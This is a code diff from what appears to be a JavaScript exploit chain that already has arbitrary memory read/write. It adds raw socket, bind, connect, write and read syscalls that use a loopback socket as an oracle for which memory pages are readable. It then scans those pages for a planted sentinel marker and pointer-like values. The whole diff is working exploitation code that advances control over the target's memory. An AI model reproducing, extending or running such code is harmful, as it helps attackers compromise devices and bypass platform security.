@@ -498,7 +498,22 @@ function run(){
                   plog("X1408S-WORKER-PING","pong="+(await rpc398Fn("ping")));
                   var markerArr=await rpc398Fn("init",0xc0de4e01,0x4eecafe0); keep.push(markerArr);
                   plog("X1408S-WORKER-INIT","m0=0x"+(markerArr[0]>>>0).toString(16)+" m1=0x"+(markerArr[1]>>>0).toString(16));
-                  _hk("[8w1] scanning pages for worker marker");
+                  _hk("[8w1] creating scan socket + enumerating pages");
+                  var scanTxFd=0n, scanRxFd=0n, scanDrain=baseAddr+0x5400n;
+                  var SA398=baseAddr+0x5200n;
+                  for(var si=0;si<16;si++) RW.write8(SA398+BigInt(si),0);
+                  RW.write8(SA398,16); RW.write8(SA398+1n,2); RW.write8(SA398+2n,0x87); RW.write8(SA398+3n,0x07);
+                  RW.write8(SA398+4n,127); RW.write8(SA398+7n,1);
+                  doSys(97,2n,2n,0n,0n,0n,22); var srx=RW.read64(SCR);
+                  doSys(104,srx,SA398,16n,0n,0n,22); var sbrv=RW.read64(SCR);
+                  doSys(97,2n,2n,0n,0n,0n,22); var stx=RW.read64(SCR);
+                  doSys(98,stx,SA398,16n,0n,0n,22); var scrv=RW.read64(SCR);
+                  var TB398=baseAddr+0x5300n; RW.write64(TB398,0x1122334455667788n);
+                  doSys(4,stx,TB398,8n,0n,0n,22); var swrv=RW.read64(SCR);
+                  plog("X1408S-SCANSOCK","rx=0x"+srx.toString(16)+" brv=0x"+sbrv.toString(16)+" tx=0x"+stx.toString(16)+" crv=0x"+scrv.toString(16)+" wrv=0x"+swrv.toString(16));
+                  var haveSock=false;
+                  if(srx>0n && stx>0n && sbrv===0n && scrv===0n && swrv===8n){ scanTxFd=stx; scanRxFd=srx; doSys(3,srx,scanDrain,16n,0n,0n,22); haveSock=true; }
+                  _hk("[8w1] scanSock="+haveSock+", enumerating pages");
                   var VEC398=baseAddr+0x3000n, mapped398=[];
                   for(var pg=0x200000000n; pg<0x207000000n; pg+=0x4000n){
                     RW.write64(VEC398,0); RW.write64(VEC398+8n,0);
@@ -509,16 +524,24 @@ function run(){
                   _hk("[8w2] pages mapped="+mapped398.length+", searching sentinel");
                   var sLo398=0xc0de4e01>>>0, sHi398=0x4eecafe0>>>0;
                   RW.setWindow(0x200000000n);
+                  var skipLow=0, skipPg=0;
                   for(var mi=0; mi<mapped398.length && !workerD; mi++){
                     var pgA=mapped398[mi];
-                    if(pgA<0x200400000n) continue;
+                    if(pgA<0x200400000n){ skipLow++; continue; }
+                    if(haveSock){
+                      doSys(4,scanTxFd,pgA+0x20n,8n,0n,0n,22);
+                      if(RW.read64(SCR)!==8n){ skipPg++; continue; }
+                      doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
+                    }
                     var winOff=Number(pgA-0x200000000n);
                     var u32x=new Uint32Array(srcView.buffer,winOff,0x1000);
-                    for(var so=0; so<0x4000; so+=4){
-                      var ui=so>>>2;
-                      if(u32x[ui]===sLo398 && u32x[ui+1]===sHi398){ workerD=pgA+BigInt(so); break; }
-                    }
+                    var foundOff=-1;
+                    if(u32x[0x88]===sLo398 && u32x[0x89]===sHi398) foundOff=0x220;
+                    else { for(var so=0; so<0x4000; so+=4){ var ui=so>>>2; if(u32x[ui]===sLo398 && u32x[ui+1]===sHi398){ foundOff=so; break; } } }
+                    if(foundOff>=0){ workerD=pgA+BigInt(foundOff); }
+                    if((mi%256)===0) plog("X1408S-SCANP","mi="+mi+"/"+mapped398.length+" pg=0x"+pgA.toString(16)+" skip="+skipPg);
                   }
+                  if(skipLow||skipPg) plog("X1408S-SKIP","skipLow="+skipLow+" skipPg="+skipPg+" sock="+haveSock);
                   if(!workerD) throw new Error("marker not found in "+mapped398.length+" pages");
                   plog("X1408S-WORKER-SCAN","D=0x"+workerD.toString(16));
                   var ptrish=function(v){ var hi=v>>32n,lo=v&0xffffffffn; return hi>0n&&hi<0x10000n&&(lo&7n)===0n; };
